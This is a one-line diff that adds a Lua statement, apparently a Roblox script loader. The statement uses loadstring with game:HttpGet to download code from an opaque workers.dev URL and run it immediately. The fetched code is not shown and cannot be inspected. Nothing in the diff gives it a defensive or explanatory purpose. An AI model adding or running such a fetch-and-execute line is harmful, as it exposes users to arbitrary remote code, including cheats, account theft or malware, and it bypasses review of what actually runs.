@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://lua-script-hosting-api.phantomflux.workers.dev/api/boot/3af75314ad68bc5f25968938ef268230ec33ea0405faaee36cea8e8131aa37ab"))()
